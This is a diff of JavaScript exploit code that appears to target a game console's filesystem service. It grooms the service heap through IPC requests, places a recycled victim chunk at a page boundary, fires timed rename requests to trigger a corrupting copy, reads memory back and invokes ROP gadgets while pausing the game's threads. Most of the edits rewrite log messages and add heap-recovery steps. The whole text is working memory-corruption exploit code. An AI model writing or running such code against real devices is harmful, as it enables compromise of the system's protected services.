- * The wave the fork fires after its grooming, on the heap steps 1 to 6 just shaped.
+ * The wave the fork fires after its grooming, on the heap the grooming just shaped.
  *
  * A rename of two 0x301 paths holds two class-42 chunks for the length of its handler, so two
  * renames in flight are the dose: 0xCC0 when both handlers are parked together, 0x660 when the
@@ -1975,7 +2297,7 @@ function signedHex(value) {
  * answers with a whole page instead, and then the window reads 0x1000, not the dose. Every path
  * is absent, so the request allocates and frees its chunks, answers 0x202, and writes nothing.
  *
- * Step 5d measured the release: closing the 128 chunks of the block returns nothing, and the
+ * The block release already measured it: closing the 128 chunks of the block returns nothing, and the
  * next allocation is what hands the page back. That is why the kick runs before the baseline
  * read: the +0x1000 of the return must not sit in the window the guards are measured in.
  *
@@ -2521,7 +2843,7 @@ function preparePlacementWave(readerSession) {
      * path stays below 0x2FF, so that copy falls in class 41 and the rename takes a single
      * class-42 chunk. The clones are deferred to wave time (handle = 1 placeholder), the same
      * way the late guards work: six domain objects held across the construction overflow the
-     * domain table and kill step 6, but after step 6 the slots are free.
+     * domain table and kill the mix, but after the mix the slots are free.
      */
     const drainers = [];
 
@@ -2577,7 +2899,7 @@ function preparePlacementWave(readerSession) {
     }
 
     /*
-     * The readback needs a storage handle, not a domain object id: the step 6 targets live in
+     * The readback needs a storage handle, not a domain object id: the targets live in
      * the arena's domain table, and ipcStorageRead sends on a session. This one costs 0x1B30
      * in the FS heap, so it is opened before the pipeline shapes anything.
      */
@@ -2645,7 +2967,7 @@ function preparePlacementWave(readerSession) {
 
             const removal = ipcDeleteFileChecked(commitHandle, COMMIT_PATH);
             created = ipcCreateFile(commitHandle, COMMIT_PATH, COMMIT_FILE_BYTES);
-            note("dirty: create answered " + hex(stale) + ", delete answered " +
+            note("Removing the stale commit file: create answered " + hex(stale) + ", delete answered " +
                 hex(removal.result) + ", retried create = " + hex(created));
         }
 
@@ -3071,7 +3393,7 @@ function measureReadback(handle, buffers) {
 /*
  * IStorage::Read (cmd 0) through the arena's domain table: the same request the session form
  * sends, boxed in a domain header the way openDomainCommand boxes its opens, with the receive
- * buffer as the request's single B descriptor. The step 6 targets only exist as domain
+ * buffer as the request's single B descriptor. The wave's readback targets only exist as domain
  * objects, so this is the only road to their content.
  */
 function buildDomainReadPacket(packet, objectId, offset, size, outputBuf) {
@@ -3198,7 +3520,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         sampleFree(readerSession, packet);
     }
 
-    note("7 readback: victim=" +
+    note("Reading the victim before the wave: victim=" +
         (readbackBefore
             ? String(readbackBefore[0].control) + "/" + String(readbackBefore[0].alias) : "?") +
         " drains=" + (prepared ? prepared.readbackDrains || 0 : 0));
@@ -3251,7 +3573,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
             const burst = openBurst(arena, packet, RELEASE_APPLY_BURST);
 
             if (!burst.ok) {
-                note("7 release apply: burst failed (" + burst.detail + ")");
+                note("Applying the release: the burst failed (" + burst.detail + ")");
                 break;
             }
 
@@ -3266,7 +3588,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
             }
         }
 
-        note("7 release apply: applied=" + (releaseApplied ? "yes" : "no") +
+        note("Applying the release: applied=" + (releaseApplied ? "yes" : "no") +
             " opens=" + applyObjects.length +
             " back=" + (released && released.ok && releaseControl.ok ?
             signedHex(released.free - releaseControl.free) : "?"));
@@ -3308,7 +3630,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
          * closed gate is a refused shot, not a miss; the skipped-wave contract carries the
          * last sample back and the cleanup closes the burst's objects above.
          */
-        note("7 wave: the release gate is closed, no page applied within " +
+        note("The release gate stayed closed: no page came back within " +
              RELEASE_APPLY_MAX_OPENS + " opens, the wave is skipped");
 
         return {kick: {ok: false, objects: []}, last: released && released.ok ? released : base};
@@ -3318,7 +3640,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
     if (!before.ok || !beforeRelease.ok || !released.ok || !base.ok) {
         const failed = [before, beforeRelease, released, base].find(sample => !sample.ok);
 
-        note("7 wave: counter read failed (" + failed.stage + ": " + failed.detail + ")");
+        note("Reading the counters failed (" + failed.stage + ": " + failed.detail + ")");
         return {kick, last: base};
     }
 
@@ -3329,7 +3651,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
     const kickLabel = kick.ok ? kick.objects.length : 0;
 
     if (!prepared) {
-        note("5d page release: close=" + signedHex(closeBytes) +
+        note("Releasing the page block: close=" + signedHex(closeBytes) +
             " kick=" + signedHex(kickBytes) + " chunks=" + block.length +
             " closes=" + closeFailures + "/" + block.length + " (wave skipped)");
 
@@ -3377,7 +3699,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         ? cloneObject(prepared.mountHandle, prepared.mountObjId) : 0;
 
     prepared.padHandle = padHandle;
-    note("7 wave: guards=" + waveGuards.length +
+    note("Launching the wave: guards=" + waveGuards.length +
         " drainers=" + prepared.drainers.length +
         " after-fill=" + hex(beforeRelease.ok ? beforeRelease.free : 0) +
         " wait=" + hex(releaseControl.ok ? releaseControl.free : 0) +
@@ -3407,7 +3729,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         const expectedDrainers = plan.longDrainers + plan.shortDrainers;
 
         if (attemptDrainers.length !== expectedDrainers) {
-            note("7 sweep: fTry=" + fTry + " armed=" + attemptDrainers.length +
+            note("Composing the sweep: f=" + fTry + " armed=" + attemptDrainers.length +
                 "/" + expectedDrainers + " action=abort");
             break;
         }
@@ -3565,7 +3887,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
 
         if (fireReason) {
             write8(prepared.triggerSource, 0n);
-            note("7 fire gate: refused (" + fireReason + "), the shot is not spent");
+            note("The fire gate refused (" + fireReason + "), the shot is not spent");
         }
 
         call_rop(F_SignalToAddress, prepared.signal + BigInt(FIRE_GATE), 1n, 0n, 0x7FFFFFFFn);
@@ -3579,7 +3901,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         const hold = prepared.commit
             ? waitForWaveGate(prepared.signal + BigInt(DONE_COMMIT)) : 0;
         /*
-         * The commit's own verdict, read per attempt. The single "7 commit" line after the
+         * The commit's own verdict, read per attempt. The single "Committing the dirty file" line after the
          * loop reads the frame the last attempt left, which hid whether the first attempt's
          * writes and cmd 10 actually went through.
          */
@@ -3696,7 +4018,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         }
 
         const sweepText = [
-            "7 sweep: fTry=" + fTry,
+            "Sweeping f=" + fTry,
             "attempt=0",
             "drainers=" + attemptDrainers.length + "/" + parkedDrainers,
             "guards=" + waveGuards.length + "/" + parkedGuards,
@@ -3737,7 +4059,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
     }
 
     if (!lastAttempt) {
-        note("7 sweep: no attempt could be composed");
+        note("Composing the sweep: no attempt could be composed");
 
         return {kick, last: base};
     }
@@ -3753,7 +4075,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
      */
     const replies = guards.map(guard => describeWaveReply(guard.packet));
 
-    note("7 stage: trigger done=" + waited +
+    note("Checking the wave's stage: trigger done=" + waited +
         " guards=" + (Number(read8(prepared.signal + BigInt(DONE_GUARD_BASE))) & 0xff) + "/" +
         (Number(read8(prepared.signal + BigInt(DONE_GUARD_BASE + 8))) & 0xff) +
         " drainers=" + attemptDrainers.map(drainer =>
@@ -3761,10 +4083,10 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         .join(",") +
         " trigger=" + (Number(read8(prepared.signal + BigInt(DONE_TRIGGER))) & 0xff));
 
-    note("7 sweep result: fTry=" + plan.f + " action=" + decision.action +
+    note("Sweep verdict: f=" + plan.f + " action=" + decision.action +
         " reason=" + decision.reason);
 
-    note("7 wave release: close=" + signedHex(closeBytes) +
+    note("Releasing the wave's page: close=" + signedHex(closeBytes) +
         " kick=" + signedHex(kickBytes) + " chunks=" + block.length +
         " closes=" + closeFailures + "/" + block.length +
         " kick-open=" + kickLabel + "/1");
@@ -3778,7 +4100,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
             " c5=" + hex(Number(read64(buffer + BigInt(at + 40))) >>> 0);
     });
 
-    note("7 packets: " + packets.join(" | "));
+    note("Reading the wave's packets: " + packets.join(" | "));
 
     /*
      * Every sample is taken after the shot, so the largest one is the live set the copy landed
@@ -3794,21 +4116,21 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
      * chunks were still allocated when the trigger's copy took its own. The guards' snapshot
      * bytes come first, then the drainers', in the order the trigger copied them.
      */
-    note("7 parked: " + parked + "/" + plan.totalWorkers +
+    note("Counting the parked requests: " + parked + "/" + plan.totalWorkers +
         " guards=" + prepared.guards.map((guard, index) =>
         Number(read8(prepared.parkedBuf + BigInt(index))) & 0xff).join(",") +
         " drainers=" + prepared.drainers.map((drainer, index) =>
         Number(read8(prepared.parkedBuf + BigInt(WAVE_GUARDS + index))) & 0xff).join(","));
-    note("7 shot: post=" + (strongest === null ? "?" : signedHex(strongest)) +
+    note("Measuring the shot: post=" + (strongest === null ? "?" : signedHex(strongest)) +
         " aim=" + hex(TRIGGER_AIM) + " path=" + hex(TRIGGER_PATH_BYTES));
-    note("7 gate: fire=" + fireLaunched + "/" + WAVE_GUARDS + "@" + fireAttempts +
+    note("Passing the fire gate: fire=" + fireLaunched + "/" + WAVE_GUARDS + "@" + fireAttempts +
         " drainers=" + drainersLaunched + "/" + attemptDrainers.length + "@" + drainAttempts +
         " charges=" + reported.map(charge =>
         charge === null ? "?" : signedHex(charge)).join(",") +
         " path=" + (pathByte === 0 ? "blanked" : hex(pathByte)) +
         " band=" + GATE_BANDS.map(band =>
         signedHex(band[0]) + ".." + signedHex(band[1])).join("|"));
-    note("7 wave: charge=" + reported.map(charge =>
+    note("Checking the dose: charge=" + reported.map(charge =>
         charge === null ? "?" : signedHex(charge)).join(",") +
         " dose=" + (reported.some(charge => charge !== null &&
             GATE_BANDS.some(band => charge >= band[0] && charge <= band[1])) ?
@@ -3817,7 +4139,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         " waiting=" + waited + " joined=" + joined.join("/"));
 
     if (prepared.commit) {
-        note("7 commit: launched=" + commitLaunched +
+        note("Committing the dirty file: launched=" + commitLaunched +
             " started=" + (Number(read8(prepared.signal + BigInt(START_COMMIT))) & 0xff) +
             " done=" + (Number(read8(prepared.signal + BigInt(DONE_COMMIT))) & 0xff) +
             " tailSlices=" + hold + " tailUs=" + (hold * 200) +
@@ -3829,12 +4151,12 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
     }
 
     if (prepared.pad && padHandle) {
-        note("7 pad: reply=" + describeWaveReply(prepared.padPacket) +
+        note("Reading the pad worker: reply=" + describeWaveReply(prepared.padPacket) +
             " started=" + (Number(read8(prepared.signal + BigInt(START_PAD))) & 0xff) +
             " done=" + (Number(read8(prepared.signal + BigInt(DONE_PAD))) & 0xff));
     }
 
-    note("7 trigger: " + triggerState +
+    await log("Triggering the copy: " + triggerState +
         " reply=" + describeWaveReply(prepared.triggerPacket) +
         " readback=" + verdict +
         " hit=" + hit +
@@ -3853,7 +4175,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
     const afterCommit = prepared?.commitHandle ? ipcCommit(prepared.commitHandle) : -1;
     const afterMs = Date.now() - afterStarted;
 
-    note("7 after: commit=0x" + (Number(afterCommit) >>> 0).toString(16) +
+    note("Committing again after the wave: commit=0x" + (Number(afterCommit) >>> 0).toString(16) +
         " ms=" + afterMs);
 
     /*
@@ -3883,7 +4205,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         const windowDelta = probeBefore.ok && probeWindow.ok ? probeWindow.free - probeBefore.free : null;
         const demandDelta = probeWindow.ok && probeAfter.ok ? probeAfter.free - probeWindow.free : null;
 
-        note("8 head probe: before=" + (probeBefore.ok ? hex(probeBefore.free) : "?") +
+        note("Probing the head after the wave: before=" + (probeBefore.ok ? hex(probeBefore.free) : "?") +
             " window=" + (windowDelta === null ? "?" : signedHex(windowDelta)) +
             " demand=" + (demandDelta === null ? "?" : signedHex(demandDelta)) +
             " after=" + (probeAfter.ok ? hex(probeAfter.free) : "?") +
@@ -3929,7 +4251,7 @@ async function holdBelowKeep({arena, readerSession, packet, keepBytes, slotsLeft
     const remainBytes = holdBytes - bulkObjects * BULK_OBJECT_BYTES;
     const fineObjects = Math.max(0, Math.min(Math.floor(remainBytes / 0x20), PAGE_OBJECTS));
 
-    note(label + " plan: free=" + (beforeHold.ok ? hex(beforeHold.free) : "?") +
+    note(label + ": planning free=" + (beforeHold.ok ? hex(beforeHold.free) : "?") +
         " keep=" + hex(keepBytes) +
         " hold=" + hex(holdBytes) +
         " bulk=" + bulkObjects + " fine=" + fineObjects);
@@ -4011,7 +4333,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
     let children = null;
 
     /*
-     * 4e. The hold FIRST, the lake's payment (ALLOC-55): eating everything above the keep
+     * The hold FIRST, the lake's payment (ALLOC-55): eating everything above the keep
      * is the hold's day job, and the lake (~400 chunks, whatever the crossing) is what it
      * eats on the way down. The keep is the wave's own slack, unchanged until the wave is
      * re-parametrized (REDESIGN §6). The hold's lights are cached serves -- no pages -- so
@@ -4020,7 +4342,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
      */
     const holdKeepBytes = (GROOM_TAIL_PAGES + 1) * EXPECTED_PAGE_BYTES;
     const held = await holdBelowKeep({arena, readerSession, packet, keepBytes: holdKeepBytes,
-        slotsLeft: BULK_OBJECT_LIMIT, label: "4e"});
+        slotsLeft: BULK_OBJECT_LIMIT, label: "Holding below the keep"});
 
     if (!held.ok) {
         return {ok: false, stage: "hold", detail: held.detail,
@@ -4028,7 +4350,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
             mixLights, hold: held.hold, fine: held.fine, last: held.held};
     }
 
-    await step("4e hold", held.held, "bulk=" + held.hold.length + "/" + held.bulk +
+    await step("Holding below the keep", held.held, "bulk=" + held.hold.length + "/" + held.bulk +
                " fine=" + (held.fine?.ok ? held.fine.objects.length : 0) + "/" + held.fineObjects +
                " keep=" + hex(holdKeepBytes));
     last = held.held;
@@ -4044,7 +4366,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
 
     const apparatusHeld = sampleFree(readerSession, packet);
 
-    await step("5e apparatus held", apparatusHeld, "objects=" + synchronizer.objects.length);
+    await step("Carving page P", apparatusHeld, "objects=" + synchronizer.objects.length);
     last = apparatusHeld;
 
     /* The retire: only the permanent keeps P; the freed chunks stay inside P's page. */
@@ -4062,7 +4384,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
 
     const pageP = sampleFree(readerSession, packet);
 
-    await step("5e page P", pageP, "retired=" + retired + "/" + (PAGE_OBJECTS - 1) +
+    await step("Retiring page P's temporaries", pageP, "retired=" + retired + "/" + (PAGE_OBJECTS - 1) +
                " permanent=" + hex(synchronizer.objects[ORDER.synchronizerPermanent]));
     last = pageP;
 
@@ -4073,7 +4395,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
     const singleRead = sampleFree(readerSession, packet);
     const singleBytes = pageP.ok && singleRead.ok ? pageP.free - singleRead.free : null;
 
-    await step("5e0 single", singleRead, "cost=" + (singleBytes === null ? "?" : hex(singleBytes)));
+    await step("Probing page P's free slots", singleRead, "cost=" + (singleBytes === null ? "?" : hex(singleBytes)));
     last = singleRead;
 
     children = openBurst(arena, packet, ORDER.synchronizerFill);
@@ -4088,13 +4410,13 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
     const fillBytes = filled.ok && singleRead.ok ? singleRead.free - filled.free : null;
     const fillExpected = ORDER.synchronizerFill * OBJECT_BYTES;
 
-    await step("5e page filled", filled, "children=" + children.objects.length +
+    await step("Filling page P", filled, "children=" + children.objects.length +
                " expected=" + hex(fillExpected) +
                (fillBytes === null ? "" : fillBytes === fillExpected ? " exact" : " MISMATCH"));
     last = filled;
 
     /*
-     * e1..eN. The fine phase, serial: it eats the hold's echo plus the faucet's refill,
+     * The window passes, serial: they eat the hold's echo plus the faucet's refill,
      * and its first front is the boundary whose chunk 0 the recycle hands to the victim.
      * Every pass pays the settle: the first covers the hold's dust, the retries cover the
      * previous pass's closes. A failed pass's lights go back -- their chunks
@@ -4137,17 +4459,17 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
         const passStart = sampleFree(readerSession, packet);
 
         if (passStart.ok && passStart.free < MIX_FINE_FLOOR_BYTES + EARLY_PASS_RECOVER_BYTES) {
-            note("e" + pass + " spin: the batch pass has not landed yet, no attempt spent");
+            note("Hunting the boundary (pass " + pass + "): the batch pass has not landed yet, no attempt spent");
             continue;
         }
 
-        note("e" + pass + " start free=" + (passStart.ok ? hex(passStart.free) : "?"));
+        note("Hunting the boundary (pass " + pass + "): starting from free=" + (passStart.ok ? hex(passStart.free) : "?"));
 
-        const mini = saturateSpanClass(readerSession, packet, arena, "e" + pass,
+        const mini = saturateSpanClass(readerSession, packet, arena, "Hunting the boundary (pass " + pass + ")",
                                        MIX_FINE_FLOOR_BYTES, EARLY_FINE_MAX_LIGHTS);
 
         if (!mini.boundary && mini.entries.length === 0) {
-            note("e" + pass + " window: the floor declines every open (the returns still in flight); settle continues, no attempt spent");
+            note("Hunting the boundary (pass " + pass + "): the floor declines every open (the returns are still in flight); no attempt spent");
             continue;
         }
 
@@ -4158,19 +4480,17 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
             floorStopsInARow++;
 
             if (floorStopsInARow >= EARLY_WINDOW_FLOOR_BUDGET) {
-                note("e" + pass + " window: two floor passes without a front -- the supply outlasts the drill;" +
+                note("Hunting the boundary (pass " + pass + "): two floor passes without a front -- the supply outlasts the drill;" +
                     " bailing to keep the next entry's poison under its cap");
                 break;
             }
 
-            note("e" + pass + " window: the fine phase spent " + mini.entries.length +
+            note("Hunting the boundary (pass " + pass + "): spent " + mini.entries.length +
                 " lights without a front" +
                 (mini.entries.length === EARLY_FINE_MAX_LIGHTS ? ", the cap" : "") +
                 "; the lights go back, settle and re-mini");
 
-            for (const light of mini.entries) {
-                closeDomainObjectNow(light.session, light.object, packet);
-            }
+            await closePassAndMeasure(mini.entries, packet, readerSession, "Hunting the boundary (pass " + pass + ")", mini.startFree);
 
             continue;
         }
@@ -4196,7 +4516,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
         }
 
         if (anchors.length < 2) {
-            note("e" + pass + " window: only " + anchors.length +
+            note("Hunting the boundary (pass " + pass + "): only " + anchors.length +
                 " holders, the span's survival rides the single anchor");
         }
 
@@ -4212,7 +4532,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
             }
 
             victim = named.entry;
-            note("e" + pass + " VICTIM RECYCLED: the boundary's chunk 0 at P+0x1000 is hers");
+            note("Hunting the boundary (pass " + pass + "): VICTIM RECYCLED, the boundary's chunk 0 at P+0x1000 is hers");
             break;
         }
 
@@ -4225,11 +4545,11 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
                 closeDomainObjectNow(arena.session, named.entry.object, packet);
             }
 
-            note("e" + pass + " window: the recycle read delta=" +
+            note("Hunting the boundary (pass " + pass + "): the recycle read delta=" +
                 (named.delta === null ? "?" : signedHex(named.delta)) +
                 " (the slab went back, not a recycle); the lights go back, settle and re-mini");
         } else {
-            note("e" + pass + " window: the victim open failed; the lights go back, settle and re-mini");
+            note("Hunting the boundary (pass " + pass + "): the victim open failed; the lights go back, settle and retry");
         }
 
         for (const light of mini.entries) {
@@ -4291,7 +4611,7 @@ async function runGroomingPipeline(readerSession, packet) {
         note("class baseline: " + classCounters.map(value => value.toString(16)).join(","));
     }
 
-    const step = (label, sample, remark) => {
+    const step = async (label, sample, remark) => {
         let movers = "";
 
         if (classCounters !== null) {
@@ -4306,7 +4626,7 @@ async function runGroomingPipeline(readerSession, packet) {
             }
         }
 
-        log(describeStep(label, last, sample, remark) + movers);
+        await log(describeStep(label, last, sample, remark) + movers);
     };
 
     const arena = createArena(packet);
@@ -4316,17 +4636,17 @@ async function runGroomingPipeline(readerSession, packet) {
         return;
     }
 
-    note("0 recount free=" + hex(last.free) + " arena root=" + hex(arena.root));
+    note("Recounting the entry heap: free=" + hex(last.free) + " arena root=" + hex(arena.root));
 
     /*
-     * 0b. The entry drain, in lights. The span class serves its own arena before it takes
+     * The entry drain, in lights. The span class serves its own arena before it takes
      * pages, and that arena carried ~270 chunks (measured 2026-12-08): every span-class open
      * is served from it and never reaches the run the aim needs. The drain empties it here,
      * where the heap can afford ~2 MiB held. It runs in lights because one session carries
      * 499 of them, so the session ceiling that stopped the 13:40 storage drain (27 arenas,
      * then the freeze after the arm) never comes into play. The first light that charges
      * pages marks the arena's end; from there every span-class allocation carves fresh, and
-     * the leftovers the grooming itself creates are all the late mix has to clean at step 6.
+     * the leftovers the grooming itself creates are all the late mix has to clean.
      */
     /*
      * The entry drain returns: the repaint theory said the game's boot aftermath would
@@ -4382,13 +4702,13 @@ async function runGroomingPipeline(readerSession, packet) {
 
         if (threads) {
             pausedGame = pauseGameThreads(threads, selfTid);
-            note("pause: threads=" + threads.length +
+            note("Pausing the game: threads=" + threads.length +
                 " paused=" + pausedGame.paused.length +
                 " failures=" + pausedGame.failures.length +
                 " self=0x" + selfTid.toString(16));
 
             for (const failure of pausedGame.failures) {
-                note("pause-fail: handle=0x" + failure.handle.toString(16) +
+                note("Pausing the game: handle=0x" + failure.handle.toString(16) +
                     " stage=" + failure.stage +
                     " rc=0x" + failure.rc.toString(16) +
                     " prio=" + failure.priority +
@@ -4403,11 +4723,15 @@ async function runGroomingPipeline(readerSession, packet) {
              * the late mix's stock, and its identity belongs in every run's log.
              */
         } else {
-            note("pause: the thread list is unavailable, the pipeline runs unpaused");
+            note("Pausing the game: the thread list is unavailable, the pipeline runs unpaused");
         }
+    } else {
+        /* The mode marker: without it, an unfrozen log reads like a pre-freeze-era run in the
+         * corpus. */
+        note("Unfrozen comparison run: the game stays live through the pipeline");
     }
 
-    let preDrain = saturateSpanClass(readerSession, packet, arena, "0b",
+    let preDrain = saturateSpanClass(readerSession, packet, arena, "Draining the span arena",
                                      EARLY_VICTIM ? EARLY_ENTRY_DRAIN_FLOOR_BYTES : ENTRY_DRAIN_FLOOR_BYTES,
                                      ENTRY_DRAIN_MAX_LIGHTS);
 
@@ -4421,11 +4745,11 @@ async function runGroomingPipeline(readerSession, packet) {
          * starved catch-up is the only incinerator (every close of ours returns), but it can
          * only eat what has landed -- so the poll comes first (the counter's climb IS the
          * landing's signal) and the storm's seconds come after it, on the landed stock. */
-        preDrain.entries.forEach(light => closeDomainObjectNow(light.session, light.object, packet));
+        await closePassAndMeasure(preDrain.entries, packet, readerSession, "Retrying the drain (cycle " + deepRetry + ")", preDrain.startFree);
 
         if (PAUSE_GAME_THREADS && pausedGame && pausedGame.paused.length > 0) {
             resumeGameThreads(pausedGame);
-            note("resume (deep retry " + deepRetry + "): the threads come back; the poll waits for the landing");
+            note("Retrying the drain (cycle " + deepRetry + "): the threads come back, the poll waits for the landing");
         }
 
         let recovered = sampleFree(readerSession, packet);
@@ -4438,12 +4762,21 @@ async function runGroomingPipeline(readerSession, packet) {
             recovered = sampleFree(readerSession, packet);
         }
 
-        note("0b retry: the recycled budget landed at " + (recovered.ok ? hex(recovered.free) : "?") +
+        note("Retrying the drain (cycle " + deepRetry + "): the recycled budget landed at " + (recovered.ok ? hex(recovered.free) : "?") +
              " after " + pollSpent + " ms of poll");
 
-        await waitMs(EARLY_DEEP_RETRY_EAT_MS);
+        const stormStart = sampleFree(readerSession, packet);
 
-        note("0b retry: the storm ate the landed stock for " + (EARLY_DEEP_RETRY_EAT_MS / 1000) + " s");
+        if (EARLY_DEEP_RETRY_EAT_MS > 0) {
+            await waitMs(EARLY_DEEP_RETRY_EAT_MS);
+        }
+
+        const stormEnd = sampleFree(readerSession, packet);
+        const eaten = stormStart.ok && stormEnd.ok ? stormStart.free - stormEnd.free : null;
+
+        note("Retrying the drain (cycle " + deepRetry + "): " + (EARLY_DEEP_RETRY_EAT_MS / 1000) +
+             " s of game time moved the counter by " + (eaten === null ? "?" : signedHex(-eaten)) +
+             (eaten !== null && eaten > 0 ? " (~" + Math.round(eaten / 0x1C48) + " lights eaten)" : ""));
 
         if (PAUSE_GAME_THREADS) {
             const retryThreads = listGameThreads();
@@ -4454,13 +4787,13 @@ async function runGroomingPipeline(readerSession, packet) {
                 /* The dance's resume must not leak into the finally's guard: the new pause
                  * owns the end-of-run resume again. */
                 resumedGame = false;
-                note("pause (deep retry " + deepRetry + "): threads=" + retryThreads.length +
+                note("Retrying the drain (cycle " + deepRetry + "): freezing the game again, threads=" + retryThreads.length +
                      " paused=" + pausedGame.paused.length +
                      " failures=" + pausedGame.failures.length);
             }
         }
 
-        preDrain = saturateSpanClass(readerSession, packet, arena, "0b retry",
+        preDrain = saturateSpanClass(readerSession, packet, arena, "Retrying the drain (cycle " + deepRetry + ")",
                                      EARLY_VICTIM ? EARLY_ENTRY_DRAIN_FLOOR_BYTES : ENTRY_DRAIN_FLOOR_BYTES,
                                      ENTRY_DRAIN_MAX_LIGHTS);
         deepAttemptCounts.push(preDrain.entries.length);
@@ -4475,14 +4808,21 @@ async function runGroomingPipeline(readerSession, packet) {
     last = sampleFree(readerSession, packet);
 
     /*
-     * Fire-and-forget, never awaited: an awaited log here yields the thread to the game loop,
-     * and on a deep boot the yield became a 6.5 s starved catch-up that put the freeze in the
-     * middle of an allocation storm (STATE-33, log 191055). The line still prints; nobody
-     * waits for it.
+     * The crossed drain is a quiet moment under the held freeze: the line waits one display
+     * frame so the operator watches the verdict before the shaping starts. The refusal path
+     * keeps STATE-33's rule -- an awaited line there became a 6.5 s starved catch-up that put
+     * the re-freeze in the middle of an allocation storm (log 191055) -- so it stays
+     * fire-and-forget and the exit's resume flushes it instead.
      */
-    note(describeStep("0b drain", last, last,
-                      "lights=" + (preDrain.boundary ? entryLights.length - 1 : entryLights.length) +
-        " crossing=" + (preDrain.boundary ? "yes" : "none")));
+    const drainSummary = describeStep("Draining the span arena", last, last,
+                                      "lights=" + (preDrain.boundary ? entryLights.length - 1 : entryLights.length) +
+        " crossing=" + (preDrain.boundary ? "yes" : "none"));
+
+    if (preDrain.boundary) {
+        await log(drainSummary);
+    } else {
+        note(drainSummary);
+    }
 
     if (INVENTORY_PROBE) {
         probeSpanInventory("after-entry-drain", readerSession, packet, arena,
@@ -4510,7 +4850,7 @@ async function runGroomingPipeline(readerSession, packet) {
         const standingLake = deepAttemptCounts.length > 1 &&
             deepAttemptCounts.every(count => count === deepAttemptCounts[0]);
 
-        note("DEEP BOOT: the entry drain spent " + entryLights.length +
+        note("The lake outlasted the drain: " + entryLights.length +
             " lights without a front; the arena is past the budget." +
             (standingLake ?
                 " The lake is standing (every cycle ate the same full budget; the menu has no work to burn): make the game work -- load a save, then resend -- or reboot." :
@@ -4522,12 +4862,27 @@ async function runGroomingPipeline(readerSession, packet) {
             const resumedDeep = resumeGameThreads(pausedGame);
 
             resumedGame = true;
-            note("resume: threads=" + pausedGame.paused.length +
+            note("Resuming the game: threads=" + pausedGame.paused.length +
                 " failures=" + resumedDeep.failures.length);
         }
 
-        entryLights.forEach(light => closeDomainObjectNow(light.session, light.object, packet));
+        await closePassAndMeasure(entryLights, packet, readerSession, "Refusing the drain", preDrain.startFree);
         closeHandle(arena.session);
+
+        /*
+         * The refusal used to return with the heap still at the floor, and the next chained run
+         * then started starved: nine of thirteen chained runs on 2026-12-10 arrived at
+         * 0x94d80 and refused without measuring anything. Recover before leaving, to the same
+         * target the normal exit uses, so a refusal costs one run and not a reboot.
+         */
+        const settled = await reconcileHeap(readerSession, packet,
+                                            Math.max(ENTRY_FREE_MIN, sampleEntry - RECOVERY_SLACK));
+
+        await log("Recovering the heap after the refusal: free=" + hex(settled.free) +
+            " entry=" + hex(sampleEntry) +
+            " recovered=" + (settled.ok ? "yes/" + settled.attempts : "no/" + settled.attempts) +
+            " curve=" + curveText(settled) +
+            " drift=" + (settled.ok ? hex(settled.free - sampleEntry) : "?"));
         return;
     }
 
@@ -4546,7 +4901,7 @@ async function runGroomingPipeline(readerSession, packet) {
             admissionVerdict = "refusal off (recalibration run): the boot continues, this crossing rides with its mix outcome.";
         }
 
-        note("ADMISSION: the entry drain crossed at " + admissionCrossing +
+        await log("The crossing is deep: " + admissionCrossing +
             " lights, past the rule's " + ADMISSION_MAX_CROSSING +
             " -- " + admissionVerdict);
 
@@ -4560,11 +4915,11 @@ async function runGroomingPipeline(readerSession, packet) {
                 const resumedAdmission = resumeGameThreads(pausedGame);
 
                 resumedGame = true;
-                note("resume: threads=" + pausedGame.paused.length +
+                note("Resuming the game: threads=" + pausedGame.paused.length +
                     " failures=" + resumedAdmission.failures.length);
             }
 
-            entryLights.forEach(light => closeDomainObjectNow(light.session, light.object, packet));
+            await closePassAndMeasure(entryLights, packet, readerSession, "Refusing the admission", preDrain.startFree);
             closeHandle(arena.session);
             return;
         }
@@ -4577,8 +4932,9 @@ async function runGroomingPipeline(readerSession, packet) {
      *
      * The placement's arrays are hoisted for the same reason, whichever chain produced
      * them: the late chain assigns them as it always did, the EARLY_VICTIM chain receives
-     * its own from runEarlyVictimPlacement and never touches the rest. The cleanup's
-     * forEach and releaseBurst are no-ops on the empty and null defaults.
+     * its own from runEarlyVictimPlacement and never touches the rest. The failure paths
+     * below still release them one burst at a time, and their forEach and releaseBurst calls
+     * are no-ops on the empty and null defaults.
      */
     let pin = null;
     let synchronizer = null;
@@ -4601,15 +4957,13 @@ async function runGroomingPipeline(readerSession, packet) {
     try {
 
         /*
-         * The plan, computed from the reading the drain left. It is logged before anything else
